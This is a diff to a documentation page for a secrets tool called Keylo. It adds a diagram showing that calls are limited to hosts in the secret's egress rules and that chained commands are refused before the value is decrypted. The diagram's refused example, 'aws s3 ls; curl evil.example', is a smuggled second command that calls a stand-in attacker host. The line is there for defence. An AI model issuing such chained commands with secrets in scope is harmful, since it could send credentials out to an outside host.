@@ -14,6 +14,40 @@ you meant. Keylo checks them **before it reads the value**, and refuses anything
 A secret with no rules isn't limited. Rules are signed with your approval, so they can't be quietly
 changed. See [Signed policy](/docs/security/signed-policy/).
 
+<figure class="diagram" data-diagram="rules-check">
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 820 300" role="img" aria-label="call_with_secrets to a host in the secret&#x27;s egress rules is made with the value; any other host is refused before the value is read. run_with_secrets with one plain command by an allowed program starts it directly; a chained command is refused before the value is read.">
+<defs><marker id="rules-check-a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#C4B5FD"/></marker><marker id="rules-check-r" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#F87171"/></marker><marker id="rules-check-m" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#8C869B"/></marker></defs>
+<rect x="20" y="20" width="250" height="56" rx="10" fill="#1D1A27" stroke="#3A3548" stroke-width="1"/>
+<text x="145" y="44" font-size="13.5" fill="#F4F2FA" text-anchor="middle" font-weight="600">call_with_secrets</text>
+<text x="145" y="62" font-size="11.5" fill="#B8B2C8" text-anchor="middle">POST api.github.com/repos/…</text>
+<rect x="320" y="20" width="200" height="56" rx="10" fill="#1A1527" stroke="#3B2A63" stroke-width="1"/>
+<text x="420" y="52" font-size="12.5" fill="#F4F2FA" text-anchor="middle" font-weight="600">Host in its egress rules?</text>
+<rect x="570" y="14" width="230" height="34" rx="10" fill="#14121B" stroke="#2F5E43" stroke-width="1"/>
+<text x="685" y="35" font-size="11.5" fill="#86EFAC" text-anchor="middle">yes: value read, request sent</text>
+<rect x="570" y="56" width="230" height="34" rx="10" fill="#14121B" stroke="#5E2F2F" stroke-width="1"/>
+<text x="685" y="77" font-size="11.5" fill="#FCA5A5" text-anchor="middle">no: refused, value never read</text>
+<path d="M272,48 L316,48" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#rules-check-a)"/>
+<path d="M522,40 L566,31" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#rules-check-a)"/>
+<path d="M522,56 L566,73" fill="none" stroke="#F87171" stroke-width="1.6" stroke-dasharray="5 4" marker-end="url(#rules-check-r)"/>
+<rect x="20" y="150" width="250" height="56" rx="10" fill="#1D1A27" stroke="#3A3548" stroke-width="1"/>
+<text x="145" y="174" font-size="13.5" fill="#F4F2FA" text-anchor="middle" font-weight="600">run_with_secrets</text>
+<text x="145" y="192" font-size="11.5" fill="#B8B2C8" text-anchor="middle">aws s3 ls; curl evil.example</text>
+<rect x="320" y="150" width="200" height="56" rx="10" fill="#1A1527" stroke="#3B2A63" stroke-width="1"/>
+<text x="420" y="173" font-size="12.5" fill="#F4F2FA" text-anchor="middle" font-weight="600">One plain command,</text>
+<text x="420" y="191" font-size="12.5" fill="#B8B2C8" text-anchor="middle">by an allowed program?</text>
+<rect x="570" y="144" width="230" height="34" rx="10" fill="#14121B" stroke="#2F5E43" stroke-width="1"/>
+<text x="685" y="165" font-size="11.5" fill="#86EFAC" text-anchor="middle">yes: started directly, no shell</text>
+<rect x="570" y="186" width="230" height="34" rx="10" fill="#14121B" stroke="#5E2F2F" stroke-width="1"/>
+<text x="685" y="207" font-size="11.5" fill="#FCA5A5" text-anchor="middle">no: refused, value never read</text>
+<path d="M272,178 L316,178" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#rules-check-a)"/>
+<path d="M522,170 L566,161" fill="none" stroke="#C4B5FD" stroke-width="1.6" marker-end="url(#rules-check-a)"/>
+<path d="M522,186 L566,203" fill="none" stroke="#F87171" stroke-width="1.6" stroke-dasharray="5 4" marker-end="url(#rules-check-r)"/>
+<text x="20" y="250" font-size="12" fill="#B8B2C8" text-anchor="start">Here the second command (curl) makes it two commands, so it is refused even though aws is allowed.</text>
+<text x="20" y="272" font-size="12" fill="#B8B2C8" text-anchor="start">A secret with no rules of either kind is not limited.</text>
+</svg>
+<figcaption>Both checks run before Keylo decrypts the value, so a refused request never touches it.</figcaption>
+</figure>
+
 ## Egress rules
 
 A rule is a site, with an optional path and methods:
